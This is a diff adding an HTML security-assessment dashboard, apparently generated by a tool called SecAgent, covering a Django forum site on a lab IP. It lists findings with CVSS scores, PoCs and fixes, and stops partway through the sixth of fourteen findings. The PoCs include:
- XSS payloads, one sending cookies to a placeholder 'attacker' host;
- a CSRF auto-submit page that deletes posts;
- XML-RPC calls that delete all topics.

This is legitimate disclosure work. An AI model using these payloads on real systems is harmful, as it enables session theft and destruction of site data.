@@ -1,0 +1,641 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SecAgent Vulnerability Dashboard</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background:#0f172a; color:#e2e8f0; padding:20px; }
+.dashboard { max-width:1200px; margin:0 auto; }
+h1 { font-size:24px; margin-bottom:8px; color:#f1f5f9; }
+.subtitle { color:#94a3b8; margin-bottom:24px; font-size:14px; }
+
+/* Stats row */
+.stats { display:flex; gap:16px; margin-bottom:24px; flex-wrap:wrap; }
+.stat-card { background:#1e293b; border-radius:8px; padding:16px 20px; flex:1; min-width:150px; }
+.stat-card .num { font-size:32px; font-weight:700; }
+.stat-card .label { color:#94a3b8; font-size:12px; text-transform:uppercase; margin-top:4px; }
+
+/* Charts */
+.charts { display:flex; gap:24px; margin-bottom:24px; flex-wrap:wrap; }
+.chart-box { background:#1e293b; border-radius:8px; padding:16px; flex:1; min-width:280px; }
+.chart-box h2 { font-size:14px; color:#94a3b8; margin-bottom:12px; text-transform:uppercase; }
+.bar-row { display:flex; align-items:center; margin-bottom:6px; }
+.bar-label { width:70px; font-size:12px; color:#94a3b8; text-align:right; padding-right:8px; }
+.bar { height:22px; border-radius:4px; display:flex; align-items:center; justify-content:flex-end; padding-right:8px; font-size:12px; font-weight:600; color:#fff; min-width:24px; transition:width 0.3s; }
+.status-item { margin-bottom:6px; font-size:14px; }
+
+/* Filters */
+.filters { margin-bottom:20px; display:flex; gap:8px; flex-wrap:wrap; }
+.filter-btn { background:#1e293b; border:1px solid #334155; color:#94a3b8; padding:6px 14px; border-radius:20px; cursor:pointer; font-size:13px; transition:all 0.2s; }
+.filter-btn:hover, .filter-btn.active { background:#3b82f6; color:#fff; border-color:#3b82f6; }
+
+/* Cards */
+.card { background:#1e293b; border-radius:8px; padding:20px; margin-bottom:16px; border-left:4px solid #334155; }
+.card[data-severity="critical"] { border-left-color:#dc2626; }
+.card[data-severity="high"] { border-left-color:#ea580c; }
+.card[data-severity="medium"] { border-left-color:#ca8a04; }
+.card[data-severity="low"] { border-left-color:#2563eb; }
+.card-header { display:flex; gap:8px; align-items:center; margin-bottom:8px; flex-wrap:wrap; }
+.fid { font-family:monospace; color:#64748b; font-size:13px; }
+.severity-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:700; color:#fff; text-transform:uppercase; }
+.status-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:600; color:#fff; }
+.category-tag { background:#334155; padding:2px 10px; border-radius:12px; font-size:11px; color:#94a3b8; }
+.card h3 { font-size:16px; margin-bottom:8px; color:#f1f5f9; }
+.summary { color:#cbd5e1; font-size:14px; line-height:1.5; margin-bottom:12px; }
+.detail { font-size:13px; color:#94a3b8; margin-bottom:8px; line-height:1.5; }
+.detail strong { color:#cbd5e1; }
+.detail pre { background:#0f172a; padding:10px; border-radius:6px; overflow-x:auto; margin-top:4px; font-size:12px; color:#e2e8f0; white-space:pre-wrap; word-break:break-all; }
+.remediation { border-top:1px solid #334155; padding-top:8px; margin-top:12px; }
+.screenshot { margin:12px 0; }
+.screenshot img { max-width:100%; border-radius:6px; border:1px solid #334155; }
+.screenshot p { font-size:12px; color:#64748b; margin-top:4px; text-align:center; }
+.missing { color:#ef4444; font-style:italic; padding:20px; text-align:center; background:#1e293b; border-radius:6px; }
+.cvss-block { background:#0f172a; padding:12px; border-radius:6px; margin:8px 0; }
+.cvss-block code { display:block; margin-bottom:8px; color:#60a5fa; font-size:12px; word-break:break-all; }
+.cvss-table { width:100%; border-collapse:collapse; font-size:12px; }
+.cvss-table td { padding:4px 8px; border-bottom:1px solid #1e293b; vertical-align:top; }
+.cvss-table td:first-child { width:30px; color:#60a5fa; font-family:monospace; white-space:nowrap; }
+.cvss-table td:last-child { color:#cbd5e1; }
+.hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="dashboard">
+  <h1>🛡️ SecAgent Vulnerability Dashboard</h1>
+  <p class="subtitle">ylinux_old Security Assessment · 14 findings · 29% verified with PoC evidence</p>
+  
+  <div class="stats">
+    <div class="stat-card"><div class="num" style="color:#f1f5f9">14</div><div class="label">Total Findings</div></div>
+    <div class="stat-card"><div class="num" style="color:#16a34a">4</div><div class="label">Verified (PoC)</div></div>
+    <div class="stat-card"><div class="num" style="color:#ca8a04">8</div><div class="label">Partial</div></div>
+    <div class="stat-card"><div class="num" style="color:#dc2626">2</div><div class="label">Unverified</div></div>
+  </div>
+  
+  <div class="charts">
+    <div class="chart-box">
+      <h2>By Severity</h2>
+      <div class="bar-row"><span class="bar-label">CRITICAL</span><div class="bar" style="width:0%;background:#dc2626">0</div></div><div class="bar-row"><span class="bar-label">HIGH</span><div class="bar" style="width:56%;background:#ea580c">5</div></div><div class="bar-row"><span class="bar-label">MEDIUM</span><div class="bar" style="width:100%;background:#ca8a04">9</div></div><div class="bar-row"><span class="bar-label">LOW</span><div class="bar" style="width:0%;background:#2563eb">0</div></div><div class="bar-row"><span class="bar-label">INFO</span><div class="bar" style="width:0%;background:#6b7280">0</div></div>
+    </div>
+    <div class="chart-box">
+      <h2>Verification Status</h2>
+      <div class="status-item"><span style="color:#16a34a">●</span> ✅ Verified: 4 (29%)</div><div class="status-item"><span style="color:#ca8a04">●</span> ⚠️ Partial: 8 (57%)</div><div class="status-item"><span style="color:#dc2626">●</span> ❌ Not Tested: 2 (14%)</div>
+    </div>
+  </div>
+  
+  <div class="filters">
+    <button class="filter-btn active" onclick="filterCards('all')">All (14)</button>
+    <button class="filter-btn" onclick="filterCards('critical')">Critical (0)</button>
+    <button class="filter-btn" onclick="filterCards('high')">High (5)</button>
+    <button class="filter-btn" onclick="filterCards('medium')">Medium (9)</button>
+    <button class="filter-btn" onclick="filterCards('verified')">✅ Verified</button>
+    <button class="filter-btn" onclick="filterCards('not_executed')">❌ Unverified</button>
+  </div>
+  
+  <div id="cards">
+    
+        <div class="card" data-severity="medium" data-category="misconfiguration" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-001</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">misconfiguration</span>
+          </div>
+          <h3>生产配置 DEBUG=True 且启用 static.serve 目录列举，泄露 URLconf/配置与附件目录结构</h3>
+          <p class="summary">根因：settings.py 将 DEBUG 设置为 True（第18行），导致 Django 的详细调试 404/500 页面（含完整 URLconf 路由列表、中间件、TEMPLATE_DIRS 等配置）对匿名用户可见；同时 urls.py 在 settings.DEBUG 为真时挂载了 django.views.static.serve 并传入 show_indexes=True（第59-62行），使 /ymedia/ 及上传附件目录 /ymedia/ydata/topics/ 可被任意匿名浏览者列举文件名。实测 http://192.168.229.128:8001/ymedia/ 返回 HTML 'Index of /' 并列出 robots.txt/bbs/themes/images/js/ydata 等目录，/ymedia/ydata/ 进一步列出 topics/ 目录，即所有用户上传的附件文件名可枚举；请求不存在路径返回 Django 调试 404 页，暴露 urlconf 中 home/admin/account/wiki/blog/bbs/ydata/lab/me/xmlrpc 全部路由。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 信息泄露：攻击者可获得完整路由地图以定位未公开/管理端点（如 /admin/ 下 reboot、email_to_all 等），并可枚举所有用户上传附件文件名（含 id-userid-原文件名形式，见 app/ydata/views.py:78 的命名规则），为后续定向攻击与隐私泄露提供素材。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```bash
+# 1) 目录列举（泄露上传附件文件名）
+curl -s http://192.168.229.128:8001/ymedia/ | head -40
+curl -s http://192.168.229.128:8001/ymedia/ydata/ | grep href
+# 进一步递归进入 topics/
+curl -s http://192.168.229.128:8001/ymedia/ydata/topics/ | grep href
+
+# 2) DEBUG 详细 404 页泄露 URLconf
+curl -s http://192.168.229.128:8001/nonexistent-page-xyz123/ | grep -i -A3 'url patterns'
+```
+预期：/ymedia/ 返回 `<title>Index of /</title>` 并列出 bbs/ themes/ images/ js/ ydata/ 等目录；404 页出现 “Using the URLconf defined in urls, Django tried these URL patterns...” 及完整路由列表。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）] GET /ymedia/ -> 200，响应体为 Django static.serve 的目录索引页（`<h1>Index of /</h1>`，条目 robots.txt、bbs/、themes/、images/、js/、1g1gasset/、ydata/）；GET /ymedia/ydata/ -> 200，`<h1>Index of ydata/</h1>`，内含 `topics/`；GET /nonexistent-page-xyz123/ -> 404，返回 Django 调试技术页（标题 `Page not found at /nonexistent-page-xyz123/`，正文 `Using the URLconf defined in urls, Django tried these URL patterns, in this order:` 后列出 ^$、^about/$、^contact/$、^admin/、^account/、^wiki/ 等全部路由）。</div>
+          <div class="screenshot"><img src="report-assets/debug-index-of-ymedia.png" alt="浏览器访问 /ymedia/ 返回的目录索引页面，可见上传目录 ydata/ 被列出" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: report-assets/debug-index-of-ymedia.png</p>'"><p>浏览器访问 /ymedia/ 返回的目录索引页面，可见上传目录 ydata/ 被列出</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 生产环境将 settings.DEBUG 置为 False（应通过环境变量/本地 settings_local 覆盖，且默认 False）；2) 删除 urls.py 中依赖 DEBUG 的 static.serve 路由，静态/媒体文件交由前端 Web 服务器托管；3) 若必须使用 static.serve，务必设置 show_indexes=False，并关闭 autoindex；4) 通过 ALLOWED_HOSTS 与自定义 404/500 模板确保不在响应中回显配置。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-002</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>wiki/editPostAJAX 缺少所有权校验，任意登录用户可编辑他人帖子（IDOR）</h3>
+          <p class="summary">根因：wiki/editPostAJAX 视图只加了 @login_required，拿到 Post 对象后直接改 body 并 save，完全未校验该 Post 是否属于当前用户。同文件里同类操作（edit_topic L217、manage_topic L242、del_post L277）都做了 `obj.user != request.user → HttpResponseForbidden` 的校验，唯独 editPostAJAX 遗漏，属于标准的 IDOR。攻击链：登录任一个普通账号 → 浏览任意 topic 页面就能从 jQuery 调用参数里拿到其他用户的 postID → POST 修改接口直接篡改他人帖子。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意已登录用户可篡改站内所有用户（含管理员）发布的帖子正文，在他人帖子中插入任意内容/恶意链接/存储型 XSS payload，造成内容完整性与站点信誉破坏。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：一个普通注册账号（<USER>/<PASSWORD>）已登录（有 session cookie）。
+
+1. 先获取一个管理员/他人帖子的 ID：
+```bash
+curl -s 'http://192.168.229.128:8001/wiki/topic/1/' | grep -o "ajax_edit_post(this, '[0-9]*')"
+# 或者直接调 ajax_show_posts 接口拿渲染好的固定 HTML
+curl -s 'http://192.168.229.128:8001/wiki/ajax_show_posts/?topicID=1'
+```
+每页里都有 `ajax_new_post(this, 'POST', '<POST_ID>')`，即受害者的 postID。
+
+2. 登录自己的普通账号，向受害者帖子的编辑接口 POST：
+```bash
+curl -s -i -b cookies.txt -X POST \
+  'http://192.168.229.128:8001/wiki/editPostAJAX/<POST_ID>/' \
+  --data-urlencode 'body=本贴已被篡改 <script>alert(document.cookie)</script>'
+```
+（csrf_token 如果被中间件生效，需带上自己会话里生成的 token；注意本项目 settings.py 的 MIDDLEWARE_CLASSES 中未引入 CsrfViewMiddleware，通常无需 token。）
+
+3. 预期：服务端返回 200 且渲染 editPostAJAX.html（其中 `{{ post.body_html|safe }}` 包含刚写入的 payload）；再次 GET `/wiki/post/<POST_ID>/` 或所在 topic 页面，可见内容已被篡改。
+
+对照：同样的修改 request 若把 postID 换成自己发的帖子则成功，而 `wiki/edit_topic/`、`wiki/del_post/` 对他人帖子会返回 403，证明缺失校验。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（对比同文件四处同类视图的所有权校验）+ http_probe 只读确认接口路由存在] 静态对比：app/wiki/views.py:217 edit_topic、:242 manage_topic、:277 del_post 均有 `if post.user != request.user: return HttpResponseForbidden(...)`，而 :447-467 editPostAJAX 只有 @login_required 无任何对象级校验。另对 /ydata/attachment/1/download/ 的只读探测被工具状态变更保护规则阻止（因该视图内部会 a.save() 递增计数），故未对写入型接口做动态验证，仅完成代码核对。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 在 editPostAJAX（以及所有基于对象 ID 的写操作视图）中增加所有权校验：
+```python
+if post.user != request.user and not request.user.has_perm('ydata.edit_post'):
+    return HttpResponseForbidden('<h1>您没有这个权限！</h1>')
+```
+更佳做法：把校验下沉到模型层/service 层（如 `post.can_edit(user)`），并要求 POST 请求并带上 CSRF token。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-003</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>account/password/reset/<key> 反射型 XSS（key 未转义拼入 HttpResponseForbidden）</h3>
+          <p class="summary">根因：password_reset 视图从 URL 路径捕获 key（正则 `.+` 允许任意字符），未命中 DB 时直接以 `'<h1>错误的 Key ： %s </h1>' % key` 拼接到 HttpResponseForbidden 响应体，未做 escape。响应 Content-Type 为 text/html 且未设 X-XSS-Protection，Django 也不对 HttpResponse 字符串做自动转义，因此构成反射型 XSS。已通过 http_probe 实测确认响应中 `<script>alert(1)</script>` 原样出现。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 反射型 XSS（无需登录）：攻击者投递形如 /account/password/reset/<payload>/ 的链接，脚本在受害者浏览器中以站点源上下文执行，可读取会话 cookie、窃取登录态、以受害者身份发起任意写操作或钓鱼。</div>
+          <div class="detail"><strong>PoC:</strong><pre>直接把 payload 放在 URL 的 key 路径段（匿名、无需登录）：
+```bash
+curl -s -i 'http://192.168.229.128:8001/account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/'
+```
+预期响应：HTTP 403，Content-Type: text/html; charset=utf-8，正文原样输出：
+```html
+<h1>错误的 Key ： <script>alert(1)</script> </h1>
+```
+浏览器中打开同一 URL 会直接弹窗（已实际探测获得以上响应）。
+
+进一步可用 `%3Cimg%20src=x%20onerror=fetch('//attacker/'%2bdocument.cookie)%3E` 窃取 cookie；注意本项目 session 采用 signed cookie 且 SECRET_KEY 硬编码在 settings.py，cookie 泄露后可直接伪造会话。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）] GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ 返回 403，content-type 为 text/html; charset=utf-8，响应体前 3000 字符为：`<h1>错误的 Key ： <script>alert(1)</script> </h1>` — 证明 URL 中的脚本标签未经任何转义直接输出。</div>
+          <div class="screenshot"><img src="report-assets/password-reset-reflected-xss.png" alt="GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ 返回 403 且响应正文原样包含 <script>alert(1)</script>" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: report-assets/password-reset-reflected-xss.png</p>'"><p>GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ 返回 403 且响应正文原样包含 <script>alert(1)</script></p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 不要将用户输入拼接进 HttpResponse 字符串：先验证 key 只匹配十六进制激活码格式（如 `if not re.match(r'^[0-9a-f]{40}$', key)` 直接返回通用错误页）；2) 输出错误信息使用模板并依赖自动转义，或 `from django.utils.html import escape; escape(key)`；3) 建议所有参数不在 0-9a-f 范围内的 key 统一返回固定错误文案，既避免 XSS 也减少激活码枚举信息泄露；4) 全局为 Django 添加 CsrfViewMiddleware/XSS 保护并配置 X-Content-Type-Options。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-004</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.0)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>XML-RPC 接口仅校凭证不校权限：任意登录用户可删除全部主题或编辑他人主题</h3>
+          <p class="summary">根因：/xmlrpc/ 端点（urls.py:47）向公网注册了一批写方法，但 lib/ylinux_xmlrpc.py 中的授权逻辑仅依靠 has_auth(user, passwd) 验证“凭据对不对”，完全没有“能不能做”的权限/所有权校验（没有 has_perm、没有 topic.user == 调用者、甚至 delete_all_topic 这种全站清空操作也只需任意用户）。因此任何自注册的普通账号都可调用 delete_all_topic 一键清空全站主题，或调 delete_topic/edit_topic 操作任意他人的主题，同时绕过 Web 层已有的 catalog.has_access() 与 topic.closed 检查。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意已注册的普通用户（甚至刚通过邮箱注册流程自建账号的人）可：
+1) 调用 delete_all_topic 无限制地删除全站所有主题（可用性彻底破坏，不可逆）；
+2) 调用 delete_topic 删除任意他人主题；
+3) 调用 edit_topic 修改任意他人主题的标题和正文（含植入存储型 XSS）；
+4) 绕过 Web 层对 Catalog 用户组（has_access）和 topic.closed 锁帖的检查。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：任何拥有有效账号口令的普通用户（如通过 /account/register/ 申请流程自建的账号），记作 <USER>/<PASSWORD>。
+
+1) 确认端点存在（只读，已实测）：
+```bash
+curl -s http://192.168.229.128:8001/xmlrpc/
+# 返回 200，页面列出已注册的 xmlrpc 方法（含 delete_topic / delete_all_topic）
+```
+
+2) 以普通用户凭据调用删除单个主题（破坏性，仅作演示；请用测试站）：
+```bash
+curl -s -X POST http://192.168.229.128:8001/xmlrpc/ -H 'Content-Type: text/xml' --data-binary '
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>delete_topic</methodName>
+  <params>
+    <param><value><int>1</int></value></param>
+    <param><value><string><USER></string></value></param>
+    <param><value><string><PASSWORD></string></value></param>
+  </params>
+</methodCall>'
+```
+预期：返回 `<boolean>1</boolean>`，且 `GET /wiki/topic/1/` 变为重定向到 topic_not_exist（证明已被删）。
+
+3) 更恶列：把方法名换成 delete_all_topic 并只传两个参数，则全站主题被清空：
+```xml
+<methodName>delete_all_topic</methodName>
+<params><param><value><string><USER></string></value></param>
+<param><value><string><PASSWORD></string></value></param></params>
+```
+预期：返回 `<boolean>1</boolean>`，全站 wiki/bbs 主题消失。（不可逆，生产环境切勿执行；本报告未实际执行。）
+
+4) 修改他人主题：`edit_topic` 传 postid=1 + 任意用户凭据即可将 topic.name 改为任意值。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（只读）] GET /xmlrpc/ 返回 200，content-type text/html，页面正文包含 “XML-RPC Service”（django_xmlrpc 的方法列表模板），确认端点公网可达且未受认证保护。代码层面：lib/ylinux_xmlrpc.py:39-45 has_auth 仅调 authenticate()，:47-58 delete_topic 与 :60-69 delete_all_topic 在 has_auth 之后直接删除；settings.py:164-174 已将两者注册到 xmlrpcdispatcher。未实际发送 XML-RPC POST（写入/删除型操作，破坏性）因此未做动态验证。</div>
+          <div class="screenshot"><img src="report-assets/xmlrpc-endpoint-methods.png" alt="GET /xmlrpc/ 返回 200 并公开列出已注册的 XML-RPC 方法" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: report-assets/xmlrpc-endpoint-methods.png</p>'"><p>GET /xmlrpc/ 返回 200 并公开列出已注册的 XML-RPC 方法</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 对所有 xmlrpc 写方法（delete_topic / delete_all_topic / edit_topic / new_topic）除了 has_auth 还必须做授权：
+```python
+u = authenticate(username=user, password=passwd)
+if not u or not u.has_perm('ydata.delete_topic'):  # 或 u.is_superuser
+    raise Fault(-1, 'Permission denied')
+```
+对 delete_topic / edit_topic 还要校验 `topic.user_id == u.id or u.has_perm(...)`；
+2) delete_all_topic 这种危险方法应删除或仅允许超级用户，并移除 settings.XMLRPC_METHODS 中的注册；
+3) edit_topic 也要像 Web 层一样校验 catalog.has_access(user) 与 topic.closed；
+4) 关闭 XMLRPC_DEBUG；生产环境如不用 XML-RPC 建议直接下线 /xmlrpc/；
+5) 修复 lib/ylinux_xmlrpc.py 缺失的 `from django.conf import settings`（new_media 目前会 NameError）。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="csrf" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-005</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.8)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">csrf</span>
+          </div>
+          <h3>全局缺失 CSRF 防护（MIDDLEWARE_CLASSES 无 CsrfViewMiddleware），写操作可被跨站请求伪造</h3>
+          <p class="summary">根因：项目自定义了认证与 session 中间件，但 MIDDLEWARE_CLASSES 中根本没有 CsrfViewMiddleware，也没有任何 @csrf_protect 装饰器；同时写操作的视图（editPostAJAX、del_post、manage_topic、add_post、ajax_login 等）都不校验 token、也不限 HTTP 方法。因此任意第三方页面可以静默地在已登录用户的身份下发起跨站请求，绕过认证执行写操作。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.8/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:N/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 只要已登录用户在浏览器中保持会话，攻击者发布的恶意页即可在其身份下执行任意写操作：删帖（/wiki/post/<id>/delete/）、删主题（/wiki/topic/<id>/delete/）、改帖（/wiki/post/<id>/editAJAX/）、发帖/回复、甚至管理员权限下的删用户/删目录/群发邮件等（只要受害者是管理员）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：受害者已在 ylinux 站点登录（有 session cookie）。
+
+1) 确认无 CSRF 中间件：settings.py:98-104 的 MIDDLEWARE_CLASSES 无 CsrfViewMiddleware；全仓库只有 templates/wiki/ajax_add_topic.html:56 一处 {% csrf_token %} 且无服务端校验。
+
+2) 攻击者页（托管在任意第三方域）：
+```html
+<!-- evil.html -->
+<form id="f" method="POST" action="http://192.168.229.128:8001/wiki/post/123/delete/">
+  <input type="hidden" name="body" value="pwned">
+</form>
+<script>document.getElementById('f').submit();</script>
+```
+也可用多个隐藏 form 遍历 1..N 批量删除所有帖子。
+
+3) 预期：服务端返回 302 重定向到 topic 页（del_post 成功），帖子被删除。目标若换成 `/wiki/post/123/editAJAX/` 并带 `body=...` 则帖子正文被改。
+
+补充：views 均未使用 @csrf_protect，Django 不会因缺少 token 而拒绝请求。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（全仓库搜索 csrf）+ http_probe 确认站点公开可达] search 'csrf' 全仓库仅命中 lib/django_xmlrpc/views.py 的 import/@csrf_exempt 与 templates/wiki/ajax_add_topic.html:56 的 {% csrf_token %}；settings.py:98-104 的 MIDDLEWARE_CLASSES 只有 CommonMiddleware、ylinux.app.sessions.middleware.SessionMiddleware、ylinux.app.account.middleware.AuthenticationMiddleware，无 CsrfViewMiddleware。http_probe GET / 返回 200，站点正常运行。未实际发跨站 POST 验证（需登录会话 + 第三方页，超出只读探测范围）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在 settings.MIDDLEWARE_CLASSES 中启用 CSRF 中间件（Django 1.x 为 `'django.middleware.csrf.CsrfViewMiddleware'`）并置于 Session 之后；
+2) 在所有写操作表单/XMLHttpRequest 中携带 CSRF token（模板加 `{% csrf_token %}`，JS 通过 `getCookie('csrftoken')` + `X-CSRFToken` 头）；
+3) 写操作视图同时限制仅接受 POST（目前 wiki/del_post、manage_topic、editPostAJAX 等 GET 也会直接执行，降低了 CSRF 门槛）；
+4) 为 session cookie 设置 SameSite=Lax/Strict；
+5) 避免用 GET 触发删除/保存。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-006</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.3)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>存储型 XSS：Wiki 回复正文经 Markdown 未开启 safe_mode 后以 |safe 渲染（post.body_html）</h3>
+          <p class="summary">根因链：用户输入的帖子正文（body）经过 Post.save() 的 `markup == 'none'` 分支用 `Markdown(extensions=['fenced_code'])` 转换，未传 safe_mode（构造函数默认 safe_mode=False，lib/markdown/__init__.py:188），因此原始 HTML 标签会原样保留在 body_html 中；随后模板 wiki/post.html:12、wiki/replayAJAX.html:16 使用 `{{ post.body_html|safe }}` 关闭自动转义，导致存储型 XSS。ajax_show_posts 视图也将 render_post() 的输出直接拼成 HttpResponse（wiki/utils.py:18 同样使用 safe），进一步扩大渲染面。已通过 http_probe 确认站点实际存在内含 <script> 的帖子且在 /wiki/post/13/ 被原样输出。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
